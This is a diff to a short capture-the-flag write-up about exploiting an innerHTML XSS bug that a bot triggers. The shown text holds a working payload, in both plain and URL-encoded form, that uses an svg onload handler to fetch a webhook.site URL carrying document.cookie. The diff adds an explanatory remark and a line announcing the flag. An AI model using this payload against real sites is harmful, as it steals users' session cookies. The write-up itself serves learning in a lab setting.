@@ -23,8 +23,10 @@ in this case an innerHTML bug is what helps us execute malicious code on the bot
 
 ![alt text](image.png)
 
-- `<svg/onload=alert(1)>` something like this should do
+- `<svg/onload=alert(1)>` something like this should do, / is ignored by most html parsers
 - so the entire solution is basically just a fetch request so its easy
 - always make sure your payload is url encoded
 - post url encode = `?list=%3Csvg%2Fonload%3Dfetch(%27https%3A%2F%2Fwebhook.site%2F70eed607-f4c0-40b3-b86d-6d367bc1ac00%2F%3Fc%3D%27%2Bdocument.cookie)%3E`
 - pre url encoded flag = `<svg/onload=fetch('https://webhook.site/70eed607-f4c0-40b3-b86d-6d367bc1ac00/?c='+document.cookie)>`
+- theres the flag
+![alt text](image-1.png)
